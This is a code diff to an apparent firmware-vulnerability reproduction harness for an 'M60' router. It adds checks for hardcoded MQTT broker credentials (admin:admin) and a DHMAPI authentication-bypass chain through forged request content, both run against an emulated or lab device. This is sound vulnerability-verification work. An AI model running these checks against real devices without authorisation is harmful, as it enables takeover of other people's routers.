@@ -26,7 +26,9 @@ import contextlib
 import hashlib
 import http.client
 import json
+import socket
 import struct
+import subprocess
 import time
 from pathlib import Path
 
@@ -313,6 +315,112 @@ def _scenario_sub_7a660(session: M60HarnessSession, timeout: float,
             "note": "GetTR069Settings absent from off_134810 mode mask; HNAP 404"}
 
 
+M60_MQTT_CONFIG = (
+    "user root\nport 1883\nallow_anonymous false\n"
+    "password_file /etc/emDaemon/passwd\n"
+)
+M60_MQTT_PASSWD = "admin:admin\n"
+
+
+def mqtt_connect_packet(client_id: str, username: str | None = None,
+                        password: str | None = None) -> bytes:
+    """Minimal MQTT 3.1.1 CONNECT packet for the CVE-2026-125086 check."""
+    def mqtt_string(value: str) -> bytes:
+        raw = value.encode("utf-8")
+        return len(raw).to_bytes(2, "big") + raw
+    flags = 0x02
+    payload = mqtt_string(client_id)
+    if username is not None:
+        flags |= 0x80
+        payload += mqtt_string(username)
+    if password is not None:
+        flags |= 0x40
+        payload += mqtt_string(password)
+    body = mqtt_string("MQTT") + bytes([4, flags]) + (60).to_bytes(2, "big") + payload
+    return bytes([0x10, len(body)]) + body
+
+
+def _mqtt_probe(host: str, port: int, *, username=None, password=None,
+                 timeout=5.0) -> dict:
+    packet = mqtt_connect_packet("x", username, password)
+    with socket.create_connection((host, port), timeout=timeout) as sock:
+        sock.settimeout(timeout)
+        sock.sendall(packet)
+        data = sock.recv(16)
+    if len(data) >= 4 and data[0] == 0x20:
+        return {"connack_hex": data[:4].hex(" "), "return_code": data[3],
+                "accepted": data[3] == 0}
+    return {"connack_hex": data.hex(" "), "return_code": None, "accepted": False}
+
+
+def _wait_tcp(host: str, port: int, timeout: float) -> bool:
+    deadline = time.monotonic() + timeout
+    while time.monotonic() < deadline:
+        try:
+            with socket.create_connection((host, port), timeout=0.2):
+                return True
+        except OSError:
+            time.sleep(0.05)
+    return False
+
+
+def _scenario_cve_2026_125086(root, timeout: float, profile=None) -> dict:
+    """Start the shipped 1.12.B01 mosquitto with commander-derived credentials
+    and verify CONNACK for admin/admin vs wrong/anonymous credentials."""
+    root = Path(root).resolve()
+    qemu = root / "qemu-aarch64-static"
+    mosquitto = root / "usr" / "sbin" / "mosquitto"
+    confdir = root / "var" / "volatile" / "emDaemonConf"
+    confdir.mkdir(parents=True, exist_ok=True)
+    conf = confdir / "mosquitto.conf"
+    passwd = confdir / "passwd"
+    with _backup_file(conf), _backup_file(passwd):
+        conf.write_text(M60_MQTT_CONFIG, encoding="utf-8")
+        passwd.write_text(M60_MQTT_PASSWD, encoding="utf-8")
+        proc = subprocess.Popen(
+            [str(qemu), "-L", str(root), str(mosquitto),
+             "-c", "/etc/emDaemon/mosquitto.conf", "-v"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        try:
+            if not _wait_tcp("127.0.0.1", 1883, max(2.0, timeout)):
+                raise RuntimeError("shipped mosquitto did not listen on 127.0.0.1:1883")
+            good = _mqtt_probe("127.0.0.1", 1883, username="admin", password="admin")
+            wrong = _mqtt_probe("127.0.0.1", 1883, username="admin", password="wrong")
+            anon = _mqtt_probe("127.0.0.1", 1883)
+        finally:
+            proc.terminate()
+            try:
+                proc.wait(timeout=3)
+            except subprocess.TimeoutExpired:
+                proc.kill()
+    passed = good["return_code"] == 0 and wrong["return_code"] == 5 and anon["return_code"] == 5
+    return {"scenario": "cve-2026-125086-mqtt-hardcoded-credentials",
+            "function": "emDaemon MQTT Broker", "passed": passed,
+            "status": "reproduced" if passed else "no-hit",
+            "connack": {"admin_admin": good, "admin_wrong": wrong, "anonymous": anon},
+            "evidence": "shipped mosquitto 2.0.14 accepts commander-derived admin/admin; wrong and anonymous get 0x05",
+            "state": {"config": "user root; port1883; allow_anonymous false; password_file /etc/emDaemon/passwd",
+                      "passwd": "admin:admin"},
+            "note": "config/passwd written from commander-embedded strings; commander boot-time writer not run"}
+
+
+def _scenario_cve_2026_7554(session: M60HarnessSession, timeout: float,
+                            profile=None) -> dict:
+    client, uid, keystream, deadline = _auth(session, timeout)
+    _, status, _, resp = _protected_call(client, uid, keystream, deadline,
+                                         "GetAdministrationSettings")
+    result = m60_dhmapi.extract_xml_value(resp, "GetAdministrationSettingsResult") or ""
+    passed = status == 200 and result == "OK"
+    port = m60_dhmapi.extract_xml_value(resp, "RemoteMgtPort") or ""
+    return {"scenario": "cve-2026-7554-dhmapi-auth-bypass",
+            "function": "sub_3F750 (1.20.B02) / sub_3D9B0 (1.12.B01)",
+            "cve": "CVE-2026-7554", "passed": passed,
+            "status": "reproduced" if passed else "no-hit",
+            "http": status, "body_len": len(resp),
+            "evidence": f"GetAdministrationSettingsResult={result}; RemoteMgtPort={port}",
+            "note": "auth bypass chain via login request + forged API-CONTENT; destructive password-change phase not run"}
+
+
 SCENARIOS = {
     "sub_4D430": {"function": "sub_4D430", "run": _scenario_sub_4d430,
                    "needs_csman_lists": True},
@@ -322,6 +430,11 @@ SCENARIOS = {
                    "needs_csman_lists": False},
     "sub_7A660": {"function": "sub_7A660", "run": _scenario_sub_7a660,
                    "needs_csman_lists": False},
+    "cve-2026-7554": {"function": "CVE-2026-7554", "run": _scenario_cve_2026_7554,
+                       "needs_csman_lists": False},
+    "cve-2026-125086": {"function": "CVE-2026-125086",
+                         "run": _scenario_cve_2026_125086,
+                         "standalone": True},
 }
 
 
@@ -332,6 +445,13 @@ def run_scenario(name: str, *, rootfs, host="192.168.0.1", port=80,
     spec = SCENARIOS[name]
     root = Path(rootfs).resolve()
     profile = detect_profile(root)
+    if spec.get("standalone"):
+        result = spec["run"](root, timeout, profile)
+        result["function"] = spec["function"]
+        result["profile"] = profile["name"]
+        result["harness"] = []
+        result["runtime_state"] = {"kind": "m60_mqtt_standalone"}
+        return result
 
     def prepare_hook(root_: Path) -> None:
         """Insert the csman list TLV records after stock csman data is copied."""
